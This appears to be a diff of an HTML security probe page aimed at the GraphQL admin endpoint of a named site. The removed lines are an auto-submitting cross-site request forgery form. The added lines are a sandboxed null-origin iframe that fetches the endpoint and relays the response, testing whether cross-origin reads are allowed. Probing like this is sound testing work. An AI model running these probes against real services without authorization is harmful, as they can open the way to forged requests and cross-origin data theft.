@@ -1,4 +1,8 @@
-<!doctype html><meta charset=utf-8><title>probe page</title><body onload="document.f.submit()"><h1>submitting</h1>
-<form name="f" method="POST" action="https://admin-api.chillbet.net/graphql" enctype="text/plain">
-<input type="hidden" name='{"query":"{__typename}","x":"' value='"}'>
-</form></body>
+<!doctype html><meta charset=utf-8><title>probe page</title><body><h1>probe</h1><pre id=o>start</pre>
+<iframe sandbox="allow-scripts" srcdoc="&lt;script&gt;
+(async()=>{let r='';try{const res=await fetch('https://admin-api.chillbet.net/graphql?query=%7B__typename%7D');r='null-origin S '+res.status+' '+await res.text();}catch(e){r='null-origin ERR '+e.name;}
+parent.postMessage(r,'*');})();
+&lt;/script&gt;"></iframe>
+<script>
+window.addEventListener('message',function(e){document.getElementById('o').textContent=String(e.data);});
+</script></body>
